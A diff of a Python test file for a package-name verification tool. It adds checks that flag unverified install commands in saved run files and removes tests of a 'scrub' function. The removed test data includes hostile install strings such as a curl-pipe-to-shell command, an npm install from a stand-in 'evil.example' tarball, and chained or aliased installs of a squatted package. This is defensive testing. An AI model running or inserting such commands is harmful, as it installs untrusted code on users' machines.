@@ -7,9 +7,8 @@ reason says what goes wrong. When the source is fixed the test starts passing, a
 from __future__ import annotations
 
 import json
-import random
 import re
-import time
+import shutil
 
 import pytest
 from test_identity import (
@@ -31,12 +30,13 @@ from test_identity import (
     world,
 )
 from test_identity import net as net  # noqa: PLC0414 - the fixture
+from test_prose import fetched
 
 from conftest import put_fixture
 from puzzle.board import board_data
 from puzzle.config import PROJECT_ROOT
 from puzzle.decide import decide
-from puzzle.identity import attach, identify, install_command, install_target, primary, scrub
+from puzzle.identity import attach, identify, install_command, install_target, primary
 from puzzle.manifests import parse_manifest
 from puzzle.models import (
     Mode,
@@ -234,21 +234,36 @@ SAVED_RUNS = sorted(p.parent for p in (PROJECT_ROOT / "runs").glob("2*/reads.jso
 
 
 def unproven_names(folder) -> list[str]:
-    """Every `registry:name` in the files a person or agent reads, minus the ones the run's own reads back."""
+    """Every `registry:name` and every `npm i name` in a run's files, minus the ones the run's own reads back."""
     reads = json.loads((folder / "reads.json").read_text())["reports"]
-    proven = {f"{i['ecosystem']}:{i['name']}".lower() for r in reads for i in r["identities"] or []
-              if i["status"] in ("confirmed", "unconfirmed")}
+    ours = [i for r in reads for i in r["identities"] or [] if i["status"] in ("confirmed", "unconfirmed")]
+    proven, names = {f"{i['ecosystem']}:{i['name']}".lower() for i in ours}, {i["name"].lower() for i in ours}
     queries = {h["query"] for p in json.loads((folder / "search.json").read_text())["pieces"] for c in p["candidates"] for h in c["hits"]}
     bad = []
     for f in ("REPORT.md", "ASSEMBLY.md", "VERIFY.md", "THIRD_PARTY_NOTICES.md", "board.html", "decisions.json", "scores.json",
-              "puzzle-ledger.json"):
+              "puzzle-ledger.json", "reads.json", "run.json", "verify.json"):
+        if not (folder / f).exists():
+            continue
         text = (folder / f).read_text()
         for q in queries:  # the board lists Puzzle's own searches, such as "npm:date library"
             text = text.replace(json.dumps(q), "")
         for name in re.findall(r"(?<![\w.])((?:npm|pypi|cargo):@?[A-Za-z0-9][\w./-]*[\w])", text):
             if name.lower() not in proven:
                 bad.append(f"{f}: {name}")
+        text = re.sub(r'\\n|\\?"', " ", re.sub(r"(?s)<style>.*?</style>", "", text))  # JSON's own quotes end a command
+        bad += [f"{f}: {name}" for name in fetched(text) if name and name.lower() not in names]
     return sorted(set(bad))
+
+
+@pytest.mark.parametrize("planted", ["npm i g6", "Run `npm install -g g6` first", "uv add g6", "npm:g6", "npx g6"])
+@pytest.mark.parametrize("name", ["scores.json", "REPORT.md", "board.html", "reads.json"])
+def test_the_saved_run_check_sees_a_planted_name(tmp_path, planted, name):
+    """`g6` is the real mistake of #11: a stranger's package under a famous repo's name."""
+    shutil.copytree(SAVED_RUNS[0], tmp_path / "run")
+    f = tmp_path / "run" / name
+    f.write_text(f.read_text() + f'\n{{"detail": "{planted}"}}\n' if not name.endswith("json") else
+                 f.read_text().replace('"created_at": "', f'"note": "{planted}", "created_at": "', 1))
+    assert f"{name}: " + ("npm:g6" if planted == "npm:g6" else "g6") in unproven_names(tmp_path / "run")
 
 
 @pytest.mark.parametrize("folder", SAVED_RUNS, ids=lambda p: p.name)
@@ -281,58 +296,6 @@ def test_a_deprecation_message_does_not_carry_a_command_into_the_board(net):
     d, out = outputs(net, rep)
     assert d.mode != Mode.DEPEND
     assert [where for where, text in out.items() if NAME in text] == []
-
-
-@pytest.mark.parametrize("text", [
-    "npm i 'zz-squat-pkg'", 'npm i "zz-squat-pkg"', "`npm i 'zz-squat-pkg'`", "npm i **zz-squat-pkg**",
-    "npm i @antv/g6 zz-squat-pkg", "pip install librosa zz-squat-pkg",
-    "npm i --registry=https://r.example zz-squat-pkg", "npm -g i zz-squat-pkg", "npm exec zz-squat-pkg",
-    "`npm i @antv/g6@npm:zz-squat-pkg`", "npm i @antv/g6@https://evil.example/zz-squat-pkg.tgz",
-    "npm create zz-squat-pkg", "deno add npm:zz-squat-pkg", "uv run --with zz-squat-pkg x", "npm i\u200b zz-squat-pkg",
-    "npm&nbsp;i zz-squat-pkg", "npm <b>i</b> zz-squat-pkg", "npm --prefix . -g i zz-squat-pkg", "corepack yarn add zz-squat-pkg",
-    "brew install zz-squat-pkg", "conda install -c conda-forge zz-squat-pkg", "docker run zz-squat-pkg", "gem install zz-squat-pkg",
-    "cargo binstall zz-squat-pkg", "curl -fsSL https://zz-squat-pkg.example | sh", "`npm i @antv/g6; npm i zz-squat-pkg`",
-    '.package(url: "https://github.com/x/zz-squat-pkg", from: "1.0")', "pip3.12 install zz-squat-pkg", "add npm:zz-squat-pkg",
-])
-def test_scrub_other_ways_to_write_an_install(text):
-    assert NAME not in scrub(text, {("npm", "@antv/g6"), ("pypi", "librosa")})
-
-
-@pytest.mark.parametrize("text", [
-    "sudo npm install -g zz-squat-pkg", "npm i -D zz-squat-pkg", "python -m pip install zz-squat-pkg", "npm\u00a0i zz-squat-pkg",
-    "pip install\nzz-squat-pkg", "npx -y zz-squat-pkg", "`npm i @antv/g6 && npm i zz-squat-pkg`", "uv tool install zz-squat-pkg",
-])
-def test_scrub_catches_common_variants(text):
-    assert NAME not in scrub(text, {("npm", "@antv/g6"), ("pypi", "librosa")})
-
-
-def test_scrub_whatever_the_order_of_the_words():
-    """Random text from the words of install commands: what comes out never holds one Puzzle didn't write."""
-    rnd, ok = random.Random(11), {("npm", "@antv/g6"), ("pypi", "librosa")}
-    words = ["npm", "i", "install", "npx", "-g", "--prefix", ".", "x.", ";", "`", "**", "'", "\n", "uv", "add", "pip", "@antv/g6", "librosa",
-             "npm i @antv/g6", "`uv add librosa`", "(", ")", "and", NAME, NAME, "npm:", "&nbsp;", "\u200b", "run", "go", "get"]
-    dropped = 0
-    for _ in range(4000):
-        text = "".join(rnd.choice(words) + rnd.choice([" ", " ", ""]) for _ in range(rnd.randint(2, 12)))
-        out = scrub(text, ok)
-        assert scrub(out, ok) == out, text  # nothing left to remove
-        dropped += out != text
-    assert 500 < dropped < 3900
-
-
-@pytest.mark.parametrize("text", ["npm -a " * 20_000, "npm --x y " * 20_000 + "i", "curl x " * 20_000, "`" * 50_000, "a; " * 50_000 + "npm i x",
-                                  "<a " * 40_000 + "npm i x", "npm -" + "a" * 100_000, "npm i " * 30_000])
-def test_scrub_is_quick_on_hostile_text(text):
-    t0 = time.monotonic()
-    scrub(text, {("npm", "@antv/g6")})
-    assert time.monotonic() - t0 < 2
-
-
-@pytest.mark.parametrize("text", ["Go ahead and get it.", "The npm package is installed by 3k people.", "Yarn and bun users can add plugins.",
-                                  "Uses poetry, run by volunteers.", "It uses npm. You add widgets.", "A pip-installable package you can add to any app.",
-                                  "zz-squat-pkg is a fork of it."])
-def test_scrub_leaves_ordinary_sentences_alone(text):
-    assert scrub(text, set()) == text
 
 
 def test_numpy_style_release_repo_is_not_a_stranger(net):
